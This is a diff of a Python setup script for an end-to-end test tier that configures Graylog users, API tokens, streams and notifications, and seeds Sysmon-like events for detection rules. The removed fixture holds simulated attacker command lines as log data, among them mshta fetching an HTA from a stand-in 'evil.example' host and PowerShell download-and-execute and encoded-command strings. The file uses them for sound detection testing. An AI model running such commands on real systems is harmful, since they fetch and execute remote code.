@@ -4,18 +4,24 @@
 Reads the server from the environment (E2E_GRAYLOG_URL, E2E_GRAYLOG_ADMIN_USER,
 E2E_GRAYLOG_ADMIN_PASSWORD, E2E_GRAYLOG_GELF_URL) and:
 
-  1. creates the user `opentide` (Administrator) and an API token for it: the
-     one opentide's connector sends as HTTP Basic `<token>:token`;
-  2. creates the index set `e2e-sysmon` and the stream `sysmon` on it (a
-     stream rule routes every message that has an `EventID` field), which the
-     rules of tests/fixtures/graylog name by the alias `sysmon`;
-  3. creates an HTTP notification, the target of the rules' `soc-slack` alias;
-  4. starts a GELF HTTP input and sends the messages of MESSAGES (Sysmon-like
-     process events, timestamps in the last half hour and on the three previous
-     UTC days), then waits until the stream's search returns them all.
+  1. creates four users, each with an API token (the secret opentide's connector sends as HTTP
+     Basic `<token>:token`):
+       - `opentide`, an Administrator (`token`);
+       - `opentide-b`, another Administrator (`token_b`): the second tenant of a two-tenant run;
+       - `e2e-reader`, the built-in `Reader` role (`token_reader`): it may search and read
+         streams of its own but holds no event definition permission;
+       - `e2e-scoped`, a role of its own with the permissions the connector documents and
+         `streams:read` on the stream `sysmon` alone (`token_scoped`): the least-privilege user;
+  2. creates the index set `e2e-sysmon` and the streams on it: `sysmon` (a stream rule routes every
+     message that has an `EventID`), `network` (`EventID` is 3) and `quiet` (`EventID` is 999:
+     nothing), which the rules name by alias;
+  3. creates two HTTP notifications, the targets of the rules' `soc-slack` and `pager` aliases,
+     and a lookup table `asset-owners` (a DNS adapter, no cache) for `event_fields` lookups;
+  4. starts a GELF HTTP input and sends the messages of seed_data.py (Sysmon-like process events:
+     ten in the last half hour, and the same ten on each of the three previous UTC days, at fixed
+     times), then waits until the streams' searches return them all.
 
-Prints one JSON object on stdout: token, stream_id, index_set_id,
-notification_id, messages. Progress goes to stderr.
+Prints one JSON object on stdout: the tokens and ids. Progress goes to stderr.
 """
 
 from __future__ import annotations
@@ -30,6 +36,10 @@ import urllib.request
 from datetime import UTC, datetime
 from typing import Any
 
+# `python3 -I` leaves the script's directory off the path: the sibling file needs it.
+sys.path.append(os.path.dirname(os.path.abspath(__file__)))
+import seed_data
+
 URL = os.environ["E2E_GRAYLOG_URL"].rstrip("/")
 USER = os.environ.get("E2E_GRAYLOG_ADMIN_USER", "admin")
 PASSWORD = os.environ["E2E_GRAYLOG_ADMIN_PASSWORD"]
@@ -40,158 +50,7 @@ ROTATION = "org.graylog2.indexer.rotation.strategies"
 RETENTION = "org.graylog2.indexer.retention.strategies"
 GELF_PORT = int(os.environ.get("E2E_GRAYLOG_GELF_CONTAINER_PORT", "12201"))
 AUTH = "Basic " + base64.b64encode(f"{USER}:{PASSWORD}".encode()).decode()
-
-MSHTA = r"c:\windows\system32\mshta.exe"
-POWERSHELL = r"c:\windows\system32\windowspowershell\v1.0\powershell.exe"
-WINWORD = r"c:\program files\microsoft office\root\office16\winword.exe"
-EXPLORER = r"c:\windows\explorer.exe"
-
-#: (minutes ago, host, fields). The rules of tests/fixtures/graylog match the
-#: mshta ones (filter, `EventID:1 AND image_lc:/.*\\mshta\.exe/`) and the
-#: winword -> powershell -enc ones (aggregation, 3 per `source` in 15 minutes).
-MESSAGES: list[tuple[float, str, dict[str, Any]]] = [
-    (
-        2,
-        "WS-01",
-        {
-            "EventID": 1,
-            "image_lc": MSHTA,
-            "parent_image_lc": EXPLORER,
-            "command_line_lc": "mshta.exe https://evil.example/a.hta",
-            "User": "alice",
-            "Domain": "CONTOSO",
-        },
-    ),
-    (
-        4,
-        "WS-02",
-        {
-            "EventID": 1,
-            "image_lc": MSHTA,
-            "parent_image_lc": EXPLORER,
-            "command_line_lc": "mshta.exe https://evil.example/b.hta",
-            "User": "bob",
-            "Domain": "CONTOSO",
-        },
-    ),
-    (
-        5,
-        "WS-03",
-        {
-            "EventID": 1,
-            "image_lc": POWERSHELL,
-            "parent_image_lc": WINWORD,
-            "command_line_lc": "powershell.exe -enc aQBlAHgA",
-            "User": "carol",
-            "Domain": "CONTOSO",
-            "ParentImage": WINWORD,
-        },
-    ),
-    (
-        6,
-        "WS-03",
-        {
-            "EventID": 1,
-            "image_lc": POWERSHELL,
-            "parent_image_lc": WINWORD,
-            "command_line_lc": "powershell.exe -encodedcommand aQBlAHgA",
-            "User": "carol",
-            "Domain": "CONTOSO",
-            "ParentImage": WINWORD,
-        },
-    ),
-    (
-        7,
-        "WS-03",
-        {
-            "EventID": 1,
-            "image_lc": POWERSHELL,
-            "parent_image_lc": "c:\\program files\\microsoft office\\root\\office16\\excel.exe",
-            "command_line_lc": "powershell.exe iex(new-object net.webclient)",
-            "User": "carol",
-            "Domain": "CONTOSO",
-            "ParentImage": "excel.exe",
-        },
-    ),
-    (
-        9,
-        "WS-04",
-        {
-            "EventID": 1,
-            "image_lc": r"c:\windows\system32\cmd.exe",
-            "parent_image_lc": EXPLORER,
-            "command_line_lc": "cmd.exe /c whoami",
-            "User": "dave",
-            "Domain": "CONTOSO",
-        },
-    ),
-    (
-        12,
-        "WS-04",
-        {
-            "EventID": 1,
-            "image_lc": r"c:\windows\system32\notepad.exe",
-            "parent_image_lc": EXPLORER,
-            "command_line_lc": "notepad.exe",
-            "User": "dave",
-            "Domain": "CONTOSO",
-        },
-    ),
-    (
-        15,
-        "WS-05",
-        {
-            "EventID": 3,
-            "image_lc": POWERSHELL,
-            "DestinationIp": "203.0.113.9",
-            "User": "erin",
-            "Domain": "CONTOSO",
-        },
-    ),
-    (
-        20,
-        "WS-05",
-        {
-            "EventID": 1,
-            "image_lc": MSHTA,
-            "parent_image_lc": EXPLORER,
-            "command_line_lc": "mshta.exe vbscript:close()",
-            "User": "erin",
-            "Domain": "CONTOSO",
-        },
-    ),
-    (
-        25,
-        "WS-06",
-        {
-            "EventID": 1,
-            "image_lc": r"c:\windows\system32\whoami.exe",
-            "parent_image_lc": EXPLORER,
-            "command_line_lc": "whoami.exe",
-            "User": "frank",
-            "Domain": "CONTOSO",
-        },
-    ),
-]
-
-
-def history() -> list[tuple[float, str, dict[str, Any]]]:
-    """The same shapes on each of the three previous whole UTC days (`opentide
-    backtest` replays whole days): an mshta run at 03:00, three encoded
-    PowerShell runs from Word on one host at 10:00, and noise at 15:00."""
-    today = datetime.now(UTC).replace(hour=0, minute=0, second=0, microsecond=0).timestamp()
-    out: list[tuple[float, str, dict[str, Any]]] = []
-    for days in (1, 2, 3):
-        midnight = today - days * 86400
-        for minute, host, fields in (
-            (180, "WS-01", MESSAGES[0][2]),
-            (600, "WS-03", MESSAGES[2][2]),
-            (601, "WS-03", MESSAGES[3][2]),
-            (602, "WS-03", MESSAGES[3][2]),
-            (900, "WS-04", MESSAGES[5][2]),
-        ):
-            out.append(((time.time() - (midnight + minute * 60)) / 60, host, fields))
-    return out
+SCOPED_ROLE = "e2e-event-definitions"
 
 
 def log(message: str) -> None:
@@ -276,25 +135,27 @@ def index_set() -> str:
     return call("POST", "/api/system/indices/index_sets", body)["id"]
 
 
-def stream(index_set_id: str) -> str:
+def stream(index_set_id: str, title: str, field: str, rule_type: int, value: str) -> str:
+    """The stream `title` on the index set, routing what its one rule matches (type 5: the field is
+    present; 1: it equals `value`)."""
     for item in call("GET", "/api/streams")["streams"]:
-        if item["title"] == STREAM:
+        if item["title"] == title:
             return item["id"]
     created = create(
         "/api/streams",
         {
-            "title": STREAM,
-            "description": "Sysmon-like process events of the end-to-end tier",
+            "title": title,
+            "description": f"{title} stream of the opentide end-to-end tier",
             "index_set_id": index_set_id,
             "matching_type": "AND",
             "remove_matches_from_default_stream": False,
             "rules": [
                 {
-                    "field": "EventID",
-                    "type": 5,
-                    "value": "",
+                    "field": field,
+                    "type": rule_type,
+                    "value": value,
                     "inverted": False,
-                    "description": "every message with an EventID",
+                    "description": f"{field} {value}".strip(),
                 }
             ],
         },
@@ -317,8 +178,7 @@ def wait_for_write_index(index_set_id: str) -> None:
     raise SystemExit(f"the write index of index set {index_set_id} is not up after 120 s")
 
 
-def notification() -> str:
-    title = "e2e soc-slack"
+def notification(title: str, description: str) -> str:
     for item in call("GET", "/api/events/notifications?per_page=100")["notifications"]:
         if item["title"] == title:
             return item["id"]
@@ -327,42 +187,122 @@ def notification() -> str:
         "/api/events/notifications",
         {
             "title": title,
-            "description": "target of the rules' soc-slack alias",
+            "description": description,
             "config": {"type": "http-notification-v1", "url": "http://127.0.0.1:9/e2e"},
         },
     )["id"]
 
 
-def token() -> str:
-    # The root user `admin` lives in the configuration file and cannot own a
-    # token, so opentide gets a user of its own: an Administrator, as wide as
-    # the least privilege the connector needs (eventdefinitions:create, read,
-    # edit and delete, and streams:read) is awkward to spell on two releases.
+def lookup_table() -> None:
+    """`asset-owners`: a lookup table an `event_fields` entry can name. A DNS adapter and no cache
+    need no file and no network."""
+    tables = call("GET", "/api/system/lookup/tables?per_page=100")["lookup_tables"]
+    if any(item["name"] == "asset-owners" for item in tables):
+        return
+    adapter = call(
+        "POST",
+        "/api/system/lookup/adapters",
+        {
+            "name": "e2e-dns",
+            "title": "e2e dns",
+            "description": "a lookup table for event_fields",
+            "config": {
+                "type": "dnslookup",
+                "lookup_type": "A",
+                "request_timeout": 1000,
+                "server_ips": "",
+                "cache_ttl_override_enabled": False,
+                "cache_ttl_override": 1,
+                "cache_ttl_override_unit": "SECONDS",
+            },
+        },
+    )
+    cache = call(
+        "POST",
+        "/api/system/lookup/caches",
+        {
+            "name": "e2e-nocache",
+            "title": "e2e no cache",
+            "description": "no cache",
+            "config": {"type": "none"},
+        },
+    )
+    call(
+        "POST",
+        "/api/system/lookup/tables",
+        {
+            "name": "asset-owners",
+            "title": "asset owners",
+            "description": "who owns a host",
+            "cache_id": cache["id"],
+            "data_adapter_id": adapter["id"],
+            "default_single_value": "",
+            "default_single_value_type": "NULL",
+            "default_multi_value": "",
+            "default_multi_value_type": "NULL",
+        },
+    )
+
+
+def user_id(username: str, roles: list[str]) -> str:
+    """The id of `username`, created with `roles` (and the end-to-end password) when it is new."""
+
     def find() -> str | None:
         users = call("GET", "/api/users")["users"]
-        return next((user["id"] for user in users if user["username"] == TOKEN_USER), None)
+        return next((user["id"] for user in users if user["username"] == username), None)
 
-    user_id = find()
-    if user_id is None:
+    found = find()
+    if found is None:
         call(
             "POST",
             "/api/users",
             {
-                "username": TOKEN_USER,
+                "username": username,
                 "password": PASSWORD,
-                "email": "opentide-e2e@example.invalid",
-                "first_name": "opentide",
+                "email": f"{username}@example.invalid",
+                "first_name": username,
                 "last_name": "e2e",
-                "roles": ["Admin"],
+                "roles": roles,
                 "permissions": [],
             },
         )
-        user_id = find()
-    if user_id is None:
-        raise SystemExit(f"the user {TOKEN_USER} was not created")
-    # A token's secret is shown once, at creation: make a fresh one each run.
+        found = find()
+    if found is None:
+        raise SystemExit(f"the user {username} was not created")
+    return found
+
+
+def token(username: str, roles: list[str]) -> str:
+    """A fresh API token of `username`. A token's secret is shown once, at creation, so each run
+    makes its own."""
     name = f"opentide-e2e-{int(time.time())}"
-    return call("POST", f"/api/users/{user_id}/tokens/{name}", {"token_ttl": "P7D"})["token"]
+    return call(
+        "POST", f"/api/users/{user_id(username, roles)}/tokens/{name}", {"token_ttl": "P7D"}
+    )["token"]
+
+
+def scoped_role(stream_id: str) -> None:
+    """The least privilege the connector documents (`eventdefinitions:create`, `read`, `edit` and
+    `delete`, and `streams:read` on the streams a definition names), on one stream. The step
+    `graylog_permissions` shows what else a deploy needs (`system:read`)."""
+    permissions = [
+        "eventdefinitions:create",
+        "eventdefinitions:read",
+        "eventdefinitions:edit",
+        "eventdefinitions:delete",
+        f"streams:read:{stream_id}",
+    ]
+    body = {
+        "name": SCOPED_ROLE,
+        "description": "opentide's documented least privilege on one stream",
+        "permissions": permissions,
+        "read_only": False,
+    }
+    names = [role["name"] for role in call("GET", "/api/roles")["roles"]]
+    if SCOPED_ROLE in names:
+        call("PUT", f"/api/roles/{SCOPED_ROLE}", body)
+    else:
+        call("POST", "/api/roles", body)
 
 
 def gelf_input() -> None:
@@ -400,13 +340,14 @@ def gelf_input() -> None:
 
 def send_messages() -> int:
     now = time.time()
-    everything = MESSAGES + history()
-    for ago, host, fields in everything:
+    midnight = datetime.now(UTC).replace(hour=0, minute=0, second=0, microsecond=0).timestamp()
+    everything = seed_data.recent(now, midnight) + seed_data.days(midnight)
+    for stamp, host, fields in everything:
         payload = {
             "version": "1.1",
             "host": host,
             "short_message": f"Sysmon event {fields['EventID']} on {host}",
-            "timestamp": round(now - ago * 60, 3),
+            "timestamp": round(stamp, 3),
             "level": 6,
         }
         payload.update({f"_{key}": value for key, value in fields.items()})
@@ -431,7 +372,7 @@ def wait_for_messages(stream_id: str, expected: int) -> None:
     body = {
         "query": "EventID:*",
         "streams": [stream_id],
-        "timerange": {"type": "relative", "range": 5 * 86400},
+        "timerange": {"type": "relative", "range": 6 * 86400},
         "size": 500,
     }
     deadline = time.time() + 180
@@ -449,13 +390,21 @@ def wait_for_messages(stream_id: str, expected: int) -> None:
 
 
 def main() -> int:
-    log("creating the API token")
-    secret = token()
-    log("creating the index set, the stream and the notification")
+    log("creating the users and their API tokens")
+    secret = token(TOKEN_USER, ["Admin"])
+    secret_b = token("opentide-b", ["Admin"])
+    secret_reader = token("e2e-reader", ["Reader"])
+    log("creating the index set, the streams, the notifications and the lookup table")
     index_set_id = index_set()
-    stream_id = stream(index_set_id)
+    stream_id = stream(index_set_id, STREAM, "EventID", 5, "")
+    network_id = stream(index_set_id, "network", "EventID", 1, "3")
+    quiet_id = stream(index_set_id, "quiet", "EventID", 1, "999")
+    scoped_role(stream_id)
+    secret_scoped = token("e2e-scoped", [SCOPED_ROLE])
     wait_for_write_index(index_set_id)
-    notification_id = notification()
+    notification_id = notification("e2e soc-slack", "target of the rules' soc-slack alias")
+    pager_id = notification("e2e pager", "target of the rules' pager alias")
+    lookup_table()
     log("starting the GELF input and sending messages")
     gelf_input()
     count = send_messages()
@@ -464,9 +413,15 @@ def main() -> int:
     json.dump(
         {
             "token": secret,
+            "token_b": secret_b,
+            "token_reader": secret_reader,
+            "token_scoped": secret_scoped,
             "stream_id": stream_id,
+            "network_id": network_id,
+            "quiet_id": quiet_id,
             "index_set_id": index_set_id,
             "notification_id": notification_id,
+            "pager_id": pager_id,
             "messages": count,
         },
         sys.stdout,
